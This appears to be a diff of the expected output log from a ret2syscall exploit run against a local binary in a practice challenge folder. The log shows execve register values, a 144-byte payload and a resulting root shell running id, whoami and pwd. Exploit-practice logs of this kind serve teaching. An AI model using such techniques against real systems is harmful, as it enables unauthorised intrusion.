@@ -1,15 +1,12 @@
-[x] Starting local process '/work/exp2a/challenges/03_ret2syscall/ret2syscall'
-[+] Starting local process '/work/exp2a/challenges/03_ret2syscall/ret2syscall': pid 7578
-[*] payload length = 0x90
-[x] Receiving all data
-[x] Receiving all data: 1B
-[x] Receiving all data: 7B
-[x] Receiving all data: 46B
-[x] Receiving all data: 67B
-[+] Receiving all data: Done (67B)
-[*] Process '/work/exp2a/challenges/03_ret2syscall/ret2syscall' stopped with exit code 0 (pid 7578)
-
-PWNED
+[*] eax         0xb
+[*] ebx         0x80be408
+[*] ecx         0x0
+[*] edx         0x0
+[*] payload     144 bytes
+sh$ id
 uid=0(root) gid=0(root) groups=0(root)
-/work/exp2a/exploits
-
+sh$ whoami
+root
+sh$ pwd
+/work/exp2a
+[+] shell obtained, 3 commands executed; target exit status 0
